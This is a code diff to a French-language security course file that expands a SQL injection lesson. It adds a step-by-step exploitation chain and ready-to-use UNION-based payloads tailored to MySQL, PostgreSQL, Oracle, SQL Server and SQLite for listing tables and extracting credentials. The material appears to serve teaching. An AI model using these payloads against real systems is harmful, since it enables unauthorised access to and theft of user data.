@@ -46,14 +46,28 @@ export const courses: Course[] = [
         code: "SELECT * FROM users WHERE username='admin' AND password='' OR '1'='1' --'",
       },
       {
-        title: '2. Enchaîner les étapes',
+        title: '2. Enchaîner les étapes (chaîne réaliste)',
         body: [
-          "Une fois l'accès obtenu, l'attaquant énumère les tables (information_schema), la structure (nombre de colonnes), puis extrait les données avec UNION SELECT.",
-          "L'erreur SQL affichée à l'écran (« SELECTs have 2 columns, expected 3 ») est une mine d'information : c'est pourquoi on ne doit jamais montrer l'erreur brute.",
+          "1. Compter les colonnes : ORDER BY n (montez jusqu'à l'erreur), ou sonder avec UNION SELECT null, null, null (une ligne de NULL en retour confirme 3 colonnes).",
+          "2. Énumérer les tables via le catalogue du SGBD (information_schema sous MySQL/PG, sqlite_master sous SQLite, all_tables sous Oracle, sys.tables sous SQL Server).",
+          "3. Extraire : UNION SELECT username, email, password FROM customers --",
+          "L'erreur SQL affichée à l'écran (« Unknown column '4' in 'order clause' ») est une mine d'information : on ne doit jamais montrer l'erreur brute.",
         ],
+        code: "SELECT username, email, password FROM customers WHERE username='' union select null, table_name, null FROM information_schema.tables -- '",
       },
       {
-        title: '3. Automatisation',
+        title: '3. Adapter selon le SGBD',
+        body: [
+          "MySQL : commentaire--, #, UNION, catalogue information_schema (table_schema=database()). Concaténation CONCAT.",
+          "PostgreSQL : -- et /* */, information_schema (table_schema='public'), ::text pour typer, concaténation ||.",
+          "Oracle : -- et /* */, aucun #, catalogue all_tables/user_tables, un SELECT sans table exige FROM dual, concaténation ||.",
+          "SQL Server : -- et /* */, catalogue sys.tables (ou information_schema), empilement de requêtes possible avec ;, concaténation +.",
+          "SQLite : -- et /* */, catalogue sqlite_master, pas d'utilisateur/de base multiples.",
+        ],
+        code: "MySQL  : ' union select null, table_name, null from information_schema.tables where table_schema=database() --\nPG     : ' union select null, table_name, null from information_schema.tables where table_schema='public' --\nOracle : ' union select null, table_name, null from all_tables where rownum <= 5 --\nMSSQL  : ' union select null, name, null from sys.tables --\nSQLite : ' union select null, name, null from sqlite_master where type='table' --",
+      },
+      {
+        title: '4. Automatisation',
         body: [
           "Des outils comme sqlmap automatisent toute la chaîne : détection, contournement de filtres (WAF), extraction. Une seule page vulnérable suffit.",
         ],
